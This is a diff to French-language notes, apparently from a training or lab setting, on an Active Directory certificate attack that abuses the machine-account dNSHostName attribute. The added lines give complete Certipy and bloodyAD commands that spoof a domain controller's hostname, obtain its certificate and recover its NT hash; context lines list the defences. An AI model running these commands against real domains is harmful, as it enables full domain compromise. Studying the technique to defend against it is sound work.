@@ -37,5 +37,7 @@ sections:
       - "**Parade** : patcher DC et CA, `MachineAccountQuota` à 0, surveiller l'attribut."
   - titre: Outils
     points:
-      - "`certipy account update -u utilisateur -p mdp -user pc01 -dns dc01.domaine.lab`"
-      - "`certipy req -ca REDFISH-CA -template Machine` puis `certipy auth -pfx`"
+
+      - "`certipy account -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -user pc01 -dns dc01.domaine.lab update` — le `dNSHostName` d'un compte machine contrôlé devient celui du DC (il faut le mot de passe du compte ; `MAQ` > 0 pour en créer un)."
+      - "`certipy req -u 'pc01$@domaine.lab' -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template Machine` — le SAN reprend le `dNSHostName` : certificat du DC, puis `certipy auth -pfx dc01.pfx -dc-ip 10.0.0.10` (hash NT du DC)."
+      - "Variante sans Certipy pour l'attribut : `bloodyAD -H 10.0.0.10 -d domaine.lab -u utilisateur -p mdp set object pc01 dNSHostName -v dc01.domaine.lab` ; restaurer l'attribut ensuite."
